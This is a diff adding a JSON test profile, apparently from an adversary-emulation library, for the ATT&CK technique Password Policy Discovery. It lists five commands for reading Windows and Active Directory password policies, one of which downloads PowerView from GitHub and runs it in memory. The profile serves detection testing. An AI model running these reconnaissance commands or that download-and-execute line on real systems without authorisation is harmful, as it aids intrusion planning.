@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1201",
+  "name": "T1201: Password Policy Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1201.",
+  "technique_ids": [
+    "T1201"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1201",
+      "technique_name": "Password Policy Discovery",
+      "name": "Examine local password policy - Windows",
+      "auto_generated_guid": "4588d243-f24e-4549-b2e3-e627acc089f6",
+      "executor": "command_prompt",
+      "command": "net accounts\n"
+    },
+    {
+      "technique_id": "T1201",
+      "technique_name": "Password Policy Discovery",
+      "name": "Examine domain password policy - Windows",
+      "auto_generated_guid": "46c2c362-2679-4ef5-aec9-0e958e135be4",
+      "executor": "command_prompt",
+      "command": "net accounts /domain\n"
+    },
+    {
+      "technique_id": "T1201",
+      "technique_name": "Password Policy Discovery",
+      "name": "Get-DomainPolicy with PowerView",
+      "auto_generated_guid": "3177f4da-3d4b-4592-8bdc-aa23d0b2e843",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1' -UseBasicParsing); Get-DomainPolicy -verbose\n"
+    },
+    {
+      "technique_id": "T1201",
+      "technique_name": "Password Policy Discovery",
+      "name": "Enumerate Active Directory Password Policy with get-addefaultdomainpasswordpolicy",
+      "auto_generated_guid": "b2698b33-984c-4a1c-93bb-e4ba72a0babb",
+      "executor": "powershell",
+      "command": "get-addefaultdomainpasswordpolicy\n"
+    },
+    {
+      "technique_id": "T1201",
+      "technique_name": "Password Policy Discovery",
+      "name": "Use of SecEdit.exe to export the local security policy (including the password policy)",
+      "auto_generated_guid": "510cc97f-56ac-4cd3-a198-d3218c23d889",
+      "executor": "command_prompt",
+      "command": "secedit.exe /export /areas SECURITYPOLICY /cfg output_mysecpol.txt\n"
+    }
+  ]
+}
